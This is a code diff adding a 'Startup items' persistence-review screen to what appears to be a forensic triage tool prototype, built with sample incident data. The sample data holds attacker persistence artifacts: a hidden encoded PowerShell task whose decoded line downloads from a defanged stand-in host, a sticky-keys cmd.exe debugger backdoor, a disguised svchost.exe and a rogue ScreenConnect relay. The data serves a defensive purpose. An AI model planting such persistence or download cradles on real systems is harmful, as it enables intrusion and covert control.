@@ -1628,6 +1628,49 @@ button:focus-visible,input:focus-visible,select:focus-visible,textarea:focus-vis
         </div>
       </sc-if>
 
+      <sc-if value="{{isPersist}}" hint-placeholder-val="{{ false }}">
+        <div style="flex: 1; min-height: 0; display: flex;">
+          <section aria-label="Where things start" style="flex: 0 1 300px; min-width: 230px; min-height: 0; display: flex; flex-direction: column; background: #ffffff; border-right: 1px solid #c6c6c8;">
+            <div style="flex: none; padding: 16px 16px 12px; display: flex; flex-direction: column; gap: 8px; border-bottom: 1px solid #e5e5ea;">
+              <button onClick="{{peBack}}" style="align-self: flex-start; border: 0; background: transparent; padding: 0; color: #0a6cdb; font-size: 13px; font-weight: 600;">‹ {{peCaseName}}</button>
+              <h1 style="margin: 0; font-size: 20px; line-height: 26px; font-weight: 700;">What starts automatically</h1>
+              <span style="font-size: 12px; line-height: 17px; color: #3c3c43;">{{peScope}}</span>
+            </div>
+            <div style="flex: 1; min-height: 0; overflow-y: auto;">
+              <sc-for list="{{peCats}}" as="pc" hint-placeholder-count="8">
+                <button onClick="{{pc.pick}}" style="{{pc.style}}"><span style="flex: 1; min-width: 0;">{{pc.label}}</span><span style="{{pc.badgeStyle}}">{{pc.badge}}</span><span style="font-size: 12px; color: #636366; min-width: 22px; text-align: right;">{{pc.count}}</span></button>
+              </sc-for>
+            </div>
+            <div style="flex: none; padding: 10px 16px; border-top: 1px solid #e5e5ea; font-size: 12px; line-height: 17px; color: #636366;">{{peProfiles}}</div>
+          </section>
+
+          <section aria-label="Items" style="flex: 1 1 560px; min-width: 0; min-height: 0; overflow-y: auto; padding: 22px 28px; display: flex; flex-direction: column; gap: 16px; background: #f2f2f7;">
+            <div style="{{peBanner.style}}"><svg aria-hidden="true" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" style="flex: none;"><path d="{{peBanner.icon}}"/></svg><span>{{peBanner.text}}</span></div>
+            <div style="display: flex; flex-wrap: wrap; align-items: center; gap: 6px;"><h2 style="flex: 1 1 auto; margin: 0; font-size: 20px; font-weight: 700;">{{peCatTitle}}</h2><sc-for list="{{peFilters}}" as="pf" hint-placeholder-count="4"><button onClick="{{pf.pick}}" style="{{pf.style}}">{{pf.label}}</button></sc-for></div>
+            <section style="flex: none; background: #ffffff; border-radius: 16px; padding: 6px 0;">
+              <div style="display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1.4fr) 128px 112px; gap: 12px; padding: 10px 20px; font-size: 12px; font-weight: 600; color: #636366;"><span>Name</span><span>What it runs</span><span>Status</span><span>First seen</span></div>
+              <sc-for list="{{peItems}}" as="pi" hint-placeholder-count="6">
+                <button onClick="{{pi.pick}}" style="{{pi.style}}"><span style="display: flex; flex-direction: column; gap: 1px; min-width: 0;"><b style="overflow-wrap: anywhere;">{{pi.name}}</b><span style="font-size: 12px; color: #636366;">{{pi.cat}}</span></span><span style="font-family: ui-monospace, Consolas, monospace; font-size: 12px; overflow-wrap: anywhere; min-width: 0;">{{pi.cmd}}</span><span style="{{pi.chip}}">{{pi.status}}</span><span style="font-size: 12px; color: {{pi.whenColor}};">{{pi.when}}</span></button>
+              </sc-for>
+              <sc-if value="{{peNone}}" hint-placeholder-val="{{ false }}"><div style="padding: 14px 20px; border-top: 1px solid #f0f0f3; font-size: 13px; color: #636366;">{{peNoneText}}</div></sc-if>
+            </section>
+            <sc-if value="{{peHasCur}}" hint-placeholder-val="{{ true }}">
+              <section style="flex: none; background: #ffffff; border-radius: 16px; padding: 16px 20px; display: flex; flex-direction: column; gap: 12px;">
+                <div style="display: flex; flex-wrap: wrap; align-items: center; gap: 10px;"><div style="flex: 1 1 300px; display: flex; flex-direction: column; gap: 4px;"><h3 style="margin: 0; font-size: 18px; font-weight: 700;">{{peName}}</h3><span style="{{peChip}} align-self: flex-start;">{{peStatus}}</span></div><button onClick="{{peMakeFinding}}" style="%P%">Make a finding…</button></div>
+                <sc-if value="{{peHasWhy}}" hint-placeholder-val="{{ true }}"><div style="display: flex; flex-direction: column; gap: 4px;"><span style="font-size: 12px; font-weight: 600; color: #a11b12;">WHY IT NEEDS REVIEW</span><sc-for list="{{peWhy}}" as="pw" hint-placeholder-count="3"><span style="font-size: 14px; line-height: 20px;">• {{pw.t}}</span></sc-for></div></sc-if>
+                <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 10px;"><sc-for list="{{peFacts}}" as="pt" hint-placeholder-count="6"><div style="background: #f2f2f7; border-radius: 12px; padding: 10px 12px; display: flex; flex-direction: column; gap: 2px;"><span style="font-size: 12px; color: #636366;">{{pt.k}}</span><span style="font-size: 13px; font-weight: 600; overflow-wrap: anywhere;">{{pt.v}}</span></div></sc-for></div>
+              </section>
+            </sc-if>
+          </section>
+
+          <section aria-label="Record" style="flex: 0 1 320px; min-width: 240px; min-height: 0; overflow-y: auto; background: #ffffff; border-left: 1px solid #c6c6c8; display: flex; flex-direction: column;">
+            <div style="flex: none; padding: 16px 18px 12px; border-bottom: 1px solid #e5e5ea; display: flex; flex-direction: column; gap: 4px;"><span style="font-size: 12px; font-weight: 600; letter-spacing: 0.04em; color: #636366;">THE RECORD, AS THE SOURCE HAS IT</span><span style="font-size: 16px; font-weight: 700;">{{peRecTitle}}</span></div>
+            <sc-for list="{{peRecRows}}" as="rr" hint-placeholder-count="6"><div style="display: flex; flex-direction: column; gap: 2px; padding: 10px 18px; border-bottom: 1px solid #f0f0f3;"><span style="font-size: 12px; color: #636366;">{{rr.k}}</span><span style="font-size: 13px; line-height: 18px; overflow-wrap: anywhere; {{rr.style}}">{{rr.v}}</span></div></sc-for>
+            <div style="flex: none; padding: 12px 18px; font-size: 12px; line-height: 17px; color: #636366;">Read from the copies the incident trace preserved. "First seen" is the earliest time the sources show, not proof of when it was created.</div>
+          </section>
+        </div>
+      </sc-if>
+
       <sc-if value="{{isRemote}}" hint-placeholder-val="{{ false }}">
         <div style="flex: 1; min-height: 0; display: flex;">
           <section aria-label="Remote access found" style="flex: 0 1 330px; min-width: 250px; min-height: 0; display: flex; flex-direction: column; background: #ffffff; border-right: 1px solid #c6c6c8;">
@@ -1947,7 +1990,7 @@ button:focus-visible,input:focus-visible,select:focus-visible,textarea:focus-vis
                 <h2 style="margin: 0; font-size: 24px; line-height: 30px; font-weight: 700;">{{cmTitle}}</h2>
                 <span style="font-size: 13px; color: #3c3c43;">{{cmSub}}</span>
               </div>
-              <sc-if value="{{cmIsCase}}" hint-placeholder-val="{{ false }}"><button onClick="{{cmRemote}}" style="%S%">Remote access</button><button onClick="{{cmFindings}}" style="%S%">{{cmFindingsLabel}}</button><button onClick="{{cmOpenCase}}" style="%P%">{{cmOpenLabel}}</button></sc-if>
+              <sc-if value="{{cmIsCase}}" hint-placeholder-val="{{ false }}"><button onClick="{{cmPersist}}" style="%S%">Startup items</button><button onClick="{{cmRemote}}" style="%S%">Remote access</button><button onClick="{{cmFindings}}" style="%S%">{{cmFindingsLabel}}</button><button onClick="{{cmOpenCase}}" style="%P%">{{cmOpenLabel}}</button></sc-if>
               <sc-if value="{{cmIsMatter}}" hint-placeholder-val="{{ true }}"><button onClick="{{cmMatterTimeline}}" style="%P%">{{cmMatterTlLabel}}</button></sc-if>
             </div>
 
@@ -2853,6 +2896,33 @@ var IT_PROFILES = [
   { id: 'ee', name: 'Elemental Enterprise – MSP', kind: 'MSP · DEFAULT FOR NEW CLIENTS', badge: 'From the Elemental private repository', source: 'elemental', isDefault: true, usedBy: 'Used by every client by default · 2 clients', tools: IT_FOUND.filter(function (f) { return f[2].indexOf('Not installed') < 0; }).map(function (f) { return [f[1], f[0], f[3], f[4], 'Elemental pack 2026.11.27']; }) },
   { id: 'nw', name: 'Northwind Shelters – in-house IT', kind: 'IN-HOUSE IT', badge: 'Made on this drive', source: 'drive', isDefault: false, usedBy: 'Used by Northwind Shelters', tools: [['Datto RMM', 'dt', 'Site', 'northwind (site ID 4471)', 'Detected on NW-IT-01, 20 Nov'], ['Microsoft Defender for Endpoint', 'mde', 'Organisation ID', 'c91d…0b7e', 'Detected on NW-IT-01, 20 Nov'], ['Google Chrome', 'chrome', 'Publisher', 'Google LLC', 'Typed in, 20 Nov']] }
 ];
+var PE_CATS = [['run', 'Run and RunOnce keys'], ['svc', 'Services'], ['task', 'Scheduled tasks'], ['startup', 'Startup folders'], ['wmi', 'WMI event subscriptions'], ['winlogon', 'Winlogon (Shell, Userinit)'], ['ifeo', 'Image File Execution Options'], ['com', 'COM hijacks (per user)'], ['bits', 'BITS jobs'], ['ext', 'Browser extensions'], ['office', 'Office add-ins'], ['lsa', 'LSA, AppInit and print monitors']];
+var PE_SAMPLE = { caseName: 'WORKSTATION-01 – incident trace', scope: 'Run 20261125-1349 · Eastern time · 12 places Windows starts programs from', window: ['2026-11-02T00:00', '2026-11-05T23:59'], profiles: 'Compared with: Elemental Enterprise – MSP (default). Microsoft-signed items are kept but shown quietly.',
+  checked: { wmi: 'No WMI event subscriptions found', bits: 'No BITS jobs pending', com: 'No per-user COM overrides', lsa: 'Only Windows defaults', office: 'No add-ins outside Microsoft and Adobe' },
+  items: [
+    { id: 'p1', cat: 'run', name: 'OneDriveUpdate', cmd: 'C:\\Users\\user1\\AppData\\Roaming\\Microsoft\\updater\\svchost.exe', status: 'review', when: '2026-11-02T16:15', signer: 'Not signed', where: 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run', sha: '3c9a…e04b', basis: 'Run key last written · file created',
+      why: ['Not signed by anyone', 'Runs from the user\'s AppData folder, where any program can write', 'Named like a Windows program (svchost.exe) but not in System32', 'First seen during the incident window, 20 minutes before ScreenConnect was installed'], rec: 'pr1' },
+    { id: 'p2', cat: 'task', name: '\\Microsoft\\Windows\\Maintenance\\SysCheck', cmd: 'powershell.exe -nop -w hidden -enc JABzAD0ATgBlAHcA…', status: 'review', when: '2026-11-03T09:52', signer: 'PowerShell (Microsoft) running an encoded command', where: 'C:\\Windows\\System32\\Tasks\\Microsoft\\Windows\\Maintenance\\SysCheck', sha: '–', basis: 'Task registration date · TaskScheduler event 106',
+      why: ['Runs encoded PowerShell in a hidden window', 'Placed under \\Microsoft\\Windows\\ to look like a Windows task', 'Registered during the 3 Nov remote session (9:41–10:06 AM)'], rec: 'pr2' },
+    { id: 'p3', cat: 'ifeo', name: 'sethc.exe → Debugger', cmd: 'C:\\Windows\\System32\\cmd.exe', status: 'review', when: '2026-11-03T10:01', signer: 'cmd.exe (Microsoft)', where: 'HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe', sha: '–', basis: 'Registry key last written',
+      why: ['Pressing Shift five times at the sign-in screen opens a command prompt as SYSTEM', 'A well-known back door; never set by normal software'], rec: 'pr3' },
+    { id: 'p4', cat: 'svc', name: 'ScreenConnect Client (9b17…0c44)', cmd: 'ScreenConnect.ClientService.exe "?h=attacker-relay.screenconnect.com…"', status: 'notyours', when: '2026-11-02T16:12', signer: 'ConnectWise, LLC', where: 'HKLM\\SYSTEM\\CurrentControlSet\\Services\\ScreenConnect Client (9b17…0c44)', sha: '8f21…77aa', basis: 'Service created · System 7045', why: ['Same product as your IT, but not your instance (see Remote access)'], rec: 'pr4' },
+    { id: 'p5', cat: 'ext', name: 'PDF Helper (Chrome)', cmd: 'Extension jhd…kqp · can read and change all sites', status: 'unknown', when: '2026-11-02T16:30', signer: 'Not from the Chrome Web Store', where: 'C:\\Users\\user1\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Extensions\\jhd…kqp', sha: '–', basis: 'Extension folder created',
+      why: ['Installed outside the Web Store', 'Can read and change every website, including the bank'], rec: 'pr5' },
+    { id: 'p6', cat: 'svc', name: 'ScreenConnect Client (5f2c…a91c)', cmd: 'ScreenConnect.ClientService.exe "?h=instance-example-relay…"', status: 'yours', profile: 'Elemental Enterprise – MSP', when: '2024-03-14T10:02', signer: 'ConnectWise, LLC', where: 'HKLM\\SYSTEM\\CurrentControlSet\\Services\\ScreenConnect Client (5f2c…a91c)', sha: '8f21…77aa', basis: 'Service created', why: [], rec: '' },
+    { id: 'p7', cat: 'run', name: 'Adobe Acrobat Update', cmd: 'C:\\Program Files (x86)\\Common Files\\Adobe\\ARM\\1.0\\AdobeARM.exe', status: 'known', when: '2025-06-02T08:14', signer: 'Adobe Inc.', where: 'HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Run', sha: '–', basis: 'Run key last written', why: [], rec: '' },
+    { id: 'p8', cat: 'run', name: 'SecurityHealth', cmd: '%windir%\\system32\\SecurityHealthSystray.exe', status: 'microsoft', when: '2025-01-10T09:00', signer: 'Microsoft Windows', where: 'HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run', sha: '–', basis: 'Run key last written', why: [], rec: '' },
+    { id: 'p9', cat: 'startup', name: 'Microsoft Teams.lnk', cmd: 'ms-teams.exe msteams:system-initiated', status: 'yours', profile: 'Elemental Enterprise – MSP', when: '2025-02-03T11:20', signer: 'Microsoft Corporation', where: 'C:\\Users\\user1\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup', sha: '–', basis: 'Shortcut created', why: [], rec: '' },
+    { id: 'p10', cat: 'winlogon', name: 'Userinit', cmd: 'C:\\Windows\\system32\\userinit.exe,', status: 'microsoft', when: '2025-01-10T09:00', signer: 'Microsoft Windows', where: 'HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon', sha: '–', basis: 'Windows default value', why: [], rec: '' }
+  ] };
+var PE_RECS = {
+  pr1: ['Run key', [['Source', 'runs\\20261125-1349\\registry\\NTUSER.DAT (copy) · user1'], ['Key', 'Software\\Microsoft\\Windows\\CurrentVersion\\Run'], ['Value name', 'OneDriveUpdate'], ['Data', 'C:\\Users\\user1\\AppData\\Roaming\\Microsoft\\updater\\svchost.exe'], ['Key last written (UTC)', '2026-11-02 21:15:44'], ['File SHA-256', '3c9a1d…e04b'], ['Signature', 'none']]],
+  pr2: ['Scheduled task', [['Source', 'runs\\20261125-1349\\tasks\\SysCheck (copy of the task XML)'], ['Registered', '2026-11-03T09:52:10 (task XML, local time)'], ['Author', 'WORKSTATION-01\\user1'], ['Trigger', 'At log on of any user; every 30 minutes'], ['Action', 'powershell.exe -nop -w hidden -enc JABzAD0ATgBlAHcA…'], ['Decoded (first line)', '$s=New-Object Net.WebClient;$s.DownloadString(\'hxxps://cdn-update[.]example/a\')…'], ['TaskScheduler event', '106 registered · record 5512']]],
+  pr3: ['Image File Execution Options', [['Source', 'runs\\20261125-1349\\registry\\SOFTWARE (copy)'], ['Key', 'Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe'], ['Value', 'Debugger = C:\\Windows\\System32\\cmd.exe'], ['Key last written (UTC)', '2026-11-03 15:01:37']]],
+  pr4: ['Service', [['Source', 'runs\\20261125-1349\\inventory.json · Services'], ['Name', 'ScreenConnect Client (9b17…0c44)'], ['Start', 'Automatic'], ['Created', 'System 7045 · 2026-11-02 21:12:58 UTC · record 70211']]],
+  pr5: ['Browser extension', [['Source', 'runs\\20261125-1349\\browser\\Chrome\\Default\\Preferences (copy)'], ['Extension ID', 'jhd…kqp'], ['Name', 'PDF Helper'], ['Install source', 'External (not the Web Store)'], ['Permissions', '<all_urls>, tabs, webRequest'], ['Installed (UTC)', '2026-11-02 21:30:05']]]
+};
+var PE_STATUS = { review: ['Needs review', '#a11b12', '#fdecea'], notyours: ['Not your instance', '#a11b12', '#fdecea'], unknown: ['Unknown publisher', '#5c3b00', '#fff4e5'], known: ['Known vendor', '#3c3c43', '#e5e5ea'], yours: ['Your IT', '#3c3c43', '#e5e5ea'], microsoft: ['Microsoft', '#636366', '#f2f2f7'] };
 var RA_SAMPLE = { caseName: 'WORKSTATION-01 – incident trace', window: ['2026-11-02T00:00', '2026-11-05T23:59'], axis: ['2026-10-28T00:00', '2026-11-08T00:00'], windowLabel: 'Incident window 2–5 Nov',
   scope: 'This computer · 28 Oct – 7 Nov 2026 · every remote tool in the catalog, Remote Desktop, Quick Assist, WinRM and SSH', profiles: 'Compared with: Elemental Enterprise – MSP (default). Change in the client\'s IT profiles.',
   tools: [
@@ -3027,7 +3097,7 @@ class Component extends DCLogic {
       oEvid: true, oBrowser: true, oWu: false, oDel: true, oHealth: true, oDays: '30', oCase: '', oMsg: '', oMsgKind: '', oProgress: 0,
       // other screens
       guideOpen: 'Five ways to use one drive', repFilter: 'all', diagFilter: 'all',
-      cmSel: 'm:dbach', cmNew: '', cmErr: '', cmCustody: false, itVals: {}, cmItEditing: false, cmItPick: [], itSel: 'ee', itStep: 2, itRole: 'msp', itPick: {}, itFoundOff: {}, itNameIn: 'Elemental Enterprise – MSP', itUseFor: 'Every new client (default)', raSel: 'sc2', raRec: '', fdSel: 'f1', fdFilter: 'all', fdRec: '', fdStatusX: {}, eQuick: false, cmOpen: 'c1', cmIn: { c1: true, c2: true, c3: false, c4: false }, cmUses: {}, ghState: 'off', uInst: {}, uSel: 'app', uPct: 0, uBusy: '', uPrev: {}, defVer: '2026.11.25', defAge: '2 days old', defAgeDays: 2, defLearned: 37, defMsg: '', defUpd: -1, eFrom: 'file', eStage: 'pick', eTab: 'checks', eRowSel: '', eChecked: {}, olSel: 'when', kpExists: false, kpUnlocked: false, kpPass: '', kpPass2: '', kpErr: '', eSel: 'phish', ePasted2: false, ePct: 0, eNet: true, eUpdated: {}, eUpdating: false, eUpdPct: 0, eWhy: {}, ePasted: E_PASTE_SAMPLE, ePasteErr: '',
+      cmSel: 'm:dbach', cmNew: '', cmErr: '', cmCustody: false, itVals: {}, cmItEditing: false, cmItPick: [], itSel: 'ee', itStep: 2, itRole: 'msp', itPick: {}, itFoundOff: {}, itNameIn: 'Elemental Enterprise – MSP', itUseFor: 'Every new client (default)', raSel: 'sc2', raRec: '', peCat: 'review', peFilter: 'all', peSel: 'p1', peRec: '', fdSel: 'f1', fdFilter: 'all', fdRec: '', fdStatusX: {}, eQuick: false, cmOpen: 'c1', cmIn: { c1: true, c2: true, c3: false, c4: false }, cmUses: {}, ghState: 'off', uInst: {}, uSel: 'app', uPct: 0, uBusy: '', uPrev: {}, defVer: '2026.11.25', defAge: '2 days old', defAgeDays: 2, defLearned: 37, defMsg: '', defUpd: -1, eFrom: 'file', eStage: 'pick', eTab: 'checks', eRowSel: '', eChecked: {}, olSel: 'when', kpExists: false, kpUnlocked: false, kpPass: '', kpPass2: '', kpErr: '', eSel: 'phish', ePasted2: false, ePct: 0, eNet: true, eUpdated: {}, eUpdating: false, eUpdPct: 0, eWhy: {}, ePasted: E_PASTE_SAMPLE, ePasteErr: '',
       fTopics: { bank: true }, fBanks: 'Example Bank', fApprovers: 'Approver A, Approver B', fPayees: 'Vendor A, Vendor B', fPayChange: '',
       olOffer: true, olAsk: true, olUsSubmit: false, olKeys: { vt: '', us: '', mx: '' }, olDraft: { vt: '', us: '', mx: '' }, olErr: {},
       setTab: 'components', comp: 'sysinternals', accepted: false, linked: { sysinternals: false, velociraptor: false, libpff: false, bulk_extractor: false }, dl: -1, dlFor: ''
@@ -3211,6 +3281,8 @@ class Component extends DCLogic {
     var a = (m && m.auth) || {}; this.setState({ cmNew: 'auth', cmErr: '', cmReason: '', mnAuthBy: a.by || '', mnAuthRole: a.role || '', mnAuthHow: a.how || '', mnAuthDate: a.dateIso || '', mnScope: a.scope || '', mnNotScope: a.notScope || '', mnAuthDoc: a.doc || '' });
   }
   raOpen(m, k) { this.go('remote', { raSel: 'sc2', raRec: '' }); }
+  peOpen(m, k) { this.go('persist', { peCat: 'review', peSel: '', peRec: '', peFilter: 'all' }); }
+  peMakeFinding(it) { this.say('Opens a new finding with this item and its record linked (prototype).'); }
   raMakeFinding(t, inWin) { this.say('Opens a new finding with this tool\'s sessions and sources already linked as supporting records (prototype).'); }
   itSave() { this.go('settings', { setTab: 'itp', toast: 'Profile saved on this drive (prototype).' }); }
   itDetectRun() { }
@@ -3261,7 +3333,7 @@ class Component extends DCLogic {
 
     // ===== navigation
     function navItem(label, icon, key) {
-      var on = s.screen === key || (key === 'cases' && (s.screen === 'findings' || s.screen === 'remote'));
+      var on = s.screen === key || (key === 'cases' && (s.screen === 'findings' || s.screen === 'remote' || s.screen === 'persist'));
       return {
         label: label, icon: ICONS[icon],
         style: 'display: flex; align-items: center; gap: 12px; min-height: 44px; padding: 0 12px; border-radius: 999px; border: 0; text-align: left; width: 100%; ' + (on ? 'background: #0a6cdb; color: #ffffff; font-weight: 600;' : 'background: transparent; color: #000000;'),
@@ -3277,7 +3349,7 @@ class Component extends DCLogic {
     var titles = {
       home: 'traceCORE 7.3', health: 'IT health check - traceCORE 7.3', usage: 'traceCORE 7.3 | Computer usage timeline', evidence: 'Evidence timeline - traceCORE 7.3',
       case: 'Case timeline - Example Bank ACH Matter', fraud: 'traceCORE 7.3 | Incident trace', offline: 'Offline examination - traceCORE 7.3',
-      checks: 'What this tool checks - traceCORE', reports: 'Reports - traceCORE', diag: 'Diagnostics - traceCORE', cases: 'Cases - traceCORE', findings: 'Findings - traceCORE', remote: 'Remote access - traceCORE', itwiz: 'IT profile - traceCORE', upd: 'Updates - traceCORE', settings: 'traceCORE - Settings', email: 'Email check - traceCORE 7.3'
+      checks: 'What this tool checks - traceCORE', reports: 'Reports - traceCORE', diag: 'Diagnostics - traceCORE', cases: 'Cases - traceCORE', findings: 'Findings - traceCORE', remote: 'Remote access - traceCORE', persist: 'Startup items - traceCORE', itwiz: 'IT profile - traceCORE', upd: 'Updates - traceCORE', settings: 'traceCORE - Settings', email: 'Email check - traceCORE 7.3'
     };
 
     // ===== home
@@ -3886,6 +3958,42 @@ class Component extends DCLogic {
       cmItSave: function () { self.itAssign(cmC, s.cmItPick || []); }
     };
 
+
+    // ===== persistence explorer (prototype: PE_SAMPLE; the app supplies the real one through peModel())
+    var PEX = self.peModel ? self.peModel() : PE_SAMPLE;
+    var peRank = { review: 0, notyours: 1, unknown: 2, known: 3, yours: 4, microsoft: 5 };
+    var peIsReview = function (it) { return it.status === 'review' || it.status === 'notyours' || it.status === 'unknown'; };
+    var peInWin = function (it) { var t = Date.parse(it.when + ':00'); return t >= Date.parse(PEX.window[0] + ':00') && t <= Date.parse(PEX.window[1] + ':00'); };
+    var peAll = PEX.items.slice().sort(function (a, b) { return (peRank[a.status] - peRank[b.status]) || (a.when < b.when ? 1 : -1); });
+    var peInCat = peAll.filter(function (it) { return s.peCat === 'review' ? peIsReview(it) : s.peCat === 'all' ? true : it.cat === s.peCat; })
+      .filter(function (it) { return s.peFilter === 'all' || (s.peFilter === 'window' ? peInWin(it) : s.peFilter === 'hide-ms' ? it.status !== 'microsoft' : true); });
+    var peCur = peAll.filter(function (it) { return it.id === s.peSel; })[0] || peInCat[0] || null;
+    var peChipF = function (st) { var c = PE_STATUS[st] || PE_STATUS.unknown; return 'font-size: 11px; font-weight: 700; padding: 2px 8px; border-radius: 999px; color: ' + c[1] + '; background: ' + c[2] + ';'; };
+    var peFmt = function (iso) { if (!iso) { return 'Not known'; } var d = new Date(Date.parse(iso + ':00')); var h = d.getHours(); return d.getDate() + ' ' + ['Jan', 'Feb', 'Mar', 'Apr', 'May', 'Jun', 'Jul', 'Aug', 'Sep', 'Oct', 'Nov', 'Dec'][d.getMonth()] + ' ' + d.getFullYear() + ', ' + (h % 12 || 12) + ':' + String(d.getMinutes()).padStart(2, '0') + ' ' + (h < 12 ? 'AM' : 'PM'); };
+    var peRev = peAll.filter(peIsReview);
+    var peRecId = s.peRec || (peCur ? peCur.rec : '');
+    var peR = PE_RECS[peRecId] || (PEX.recs ? PEX.recs[peRecId] : null);
+    var peVals = {
+      isPersist: s.screen === 'persist', peCaseName: PEX.caseName, peScope: PEX.scope, peProfiles: PEX.profiles, peBack: function () { self.go('cases'); },
+      peCats: [['review', 'Needs review'], ['all', 'Everything']].concat(PE_CATS).map(function (c) { var on = s.peCat === c[0]; var list = c[0] === 'review' ? peRev : c[0] === 'all' ? peAll : peAll.filter(function (it) { return it.cat === c[0]; }); var bad = list.filter(peIsReview).length;
+        return { label: c[1], count: list.length || (PEX.checked && PEX.checked[c[0]] ? '0' : list.length), badge: bad && c[0] !== 'review' ? String(bad) : '', badgeStyle: bad && c[0] !== 'review' ? 'font-size: 11px; font-weight: 700; padding: 1px 7px; border-radius: 999px; background: #fdecea; color: #a11b12;' : 'display: none;',
+          pick: function () { self.setState({ peCat: c[0], peSel: '', peRec: '' }); }, style: 'width: 100%; display: flex; align-items: center; gap: 8px; min-height: 40px; padding: 0 16px; border: 0; text-align: left; font-size: 14px; ' + (on ? 'background: #e8f1fc; box-shadow: inset 3px 0 0 #0a6cdb; font-weight: 600;' : 'background: #ffffff;') + (c[0] === 'all' ? ' border-bottom: 1px solid #e5e5ea;' : '') }; }),
+      peBanner: PEX.noRun ? { text: PEX.scope, icon: 'M12 8v4M12 16v.01M12 3a9 9 0 1 0 0 18 9 9 0 0 0 0-18z', style: 'flex: none; display: flex; gap: 10px; padding: 12px 16px; border-radius: 14px; background: #e5e5ea; color: #3c3c43; font-size: 14px;' } : peRev.length ? { text: peRev.length + ' item' + (peRev.length === 1 ? '' : 's') + ' set to start automatically need review' + (peRev.filter(peInWin).length ? ', ' + peRev.filter(peInWin).length + ' first seen during the incident window.' : '.') + ' Everything else is signed by Microsoft, a known vendor, or your IT.', icon: 'M12 9v4M12 17v.01M10.3 3.9L1.8 18a2 2 0 0 0 1.7 3h17a2 2 0 0 0 1.7-3L13.7 3.9a2 2 0 0 0-3.4 0z', style: 'flex: none; display: flex; gap: 10px; align-items: flex-start; padding: 12px 16px; border-radius: 14px; background: #fdecea; color: #7a140c; font-size: 14px; line-height: 20px;' }
+        : { text: 'Nothing that starts automatically needs review.', icon: 'M5 12l4 4 10-10', style: 'flex: none; display: flex; gap: 10px; padding: 12px 16px; border-radius: 14px; background: #e3f6e8; color: #1c6b31; font-size: 14px;' },
+      peCatTitle: (([['review', 'Needs review'], ['all', 'Everything']].concat(PE_CATS)).filter(function (c) { return c[0] === s.peCat; })[0] || ['', ''])[1],
+      peFilters: [['all', 'All'], ['window', 'First seen in the window'], ['hide-ms', 'Hide Microsoft']].map(function (f) { var on = s.peFilter === f[0]; return { label: f[1], pick: function () { self.setState({ peFilter: f[0] }); }, style: 'min-height: 30px; padding: 0 11px; border-radius: 999px; font-size: 12px; ' + (on ? 'border: 0; background: #0a6cdb; color: #ffffff; font-weight: 600;' : 'border: 1px solid #c6c6c8; background: #ffffff;') }; }),
+      peItems: peInCat.map(function (it) { var on = peCur && it.id === peCur.id; var w = peInWin(it);
+        return { name: it.name, cat: ((PE_CATS.filter(function (c) { return c[0] === it.cat; })[0]) || ['', ''])[1], cmd: it.cmd, status: (PE_STATUS[it.status] || PE_STATUS.unknown)[0] + (it.status === 'yours' && it.profile ? ' · ' + it.profile.split(' – ')[0] : ''), chip: peChipF(it.status) + ' align-self: flex-start; justify-self: start;',
+          when: peFmt(it.when) + (w ? ' · in window' : ''), whenColor: w ? '#a11b12' : '#636366', pick: function () { self.setState({ peSel: it.id, peRec: '' }); },
+          style: 'width: 100%; display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1.4fr) 128px 112px; gap: 12px; align-items: start; padding: 11px 20px; border: 0; border-top: 1px solid #f0f0f3; text-align: left; font-size: 13px; line-height: 18px; ' + (on ? 'background: #e8f1fc; box-shadow: inset 3px 0 0 #0a6cdb;' : 'background: transparent;') + (it.status === 'microsoft' ? ' color: #636366;' : '') }; }),
+      peNone: !peInCat.length, peNoneText: PEX.noRun ? PEX.scope : (PEX.checked && PEX.checked[s.peCat] ? PEX.checked[s.peCat] + (/^(Could not|Not collected|Not checked)/.test(PEX.checked[s.peCat]) ? '.' : '. Checked in the preserved copies.') : 'Nothing here.'),
+      peHasCur: !!peCur, peName: peCur ? peCur.name : '', peChip: peCur ? peChipF(peCur.status) : '', peStatus: peCur ? (PE_STATUS[peCur.status] || PE_STATUS.unknown)[0] + (peCur.status === 'yours' && peCur.profile ? ' · ' + peCur.profile : '') : '',
+      peHasWhy: !!peCur && peCur.why.length > 0, peWhy: peCur ? peCur.why.map(function (t) { return { t: t }; }) : [],
+      peFacts: peCur ? [['Runs', peCur.cmd], ['Signed by', peCur.signer], ['Where it is set', peCur.where], ['First seen', peCur.when ? peFmt(peCur.when) + ' (' + peCur.basis + ')' : 'Not known'], ['File SHA-256', peCur.sha]].map(function (f) { return { k: f[0], v: f[1] }; }) : [],
+      peRecTitle: peR ? peR[0] : 'No raw record for this item', peRecRows: peR ? peR[1].map(function (r) { return { k: r[0], v: r[1], style: /Data|Action|Decoded|Key|SHA|ID|Value/.test(r[0]) ? 'font-family: ui-monospace, Consolas, monospace; font-size: 12px;' : '' }; }) : [],
+      peMakeFinding: function () { if (peCur) { self.peMakeFinding(peCur); } },
+      cmPersist: function () { self.peOpen(cmM, cmK); }
+    };
     // ===== remote access audit (prototype: RA_SAMPLE; the app supplies the real one through raModel())
     var RAX = self.raModel ? self.raModel() : RA_SAMPLE;
     var raCur = RAX.tools.filter(function (t) { return t.id === s.raSel; })[0] || RAX.tools[0] || null;
@@ -4022,10 +4130,10 @@ class Component extends DCLogic {
     };
     var olKv = olK ? olVals.olKeys.filter(function (x, i) { return OL_KEYS[i][0] === olK[0]; })[0] : null;
     olVals.olDetSetDraft = olKv ? olKv.setDraft : null; olVals.olDetSave = olKv ? olKv.save : null; olVals.olDetGet = olKv ? olKv.get : null; olVals.olDetTest = olKv ? olKv.test : null; olVals.olDetRemove = olKv ? olKv.remove : null;
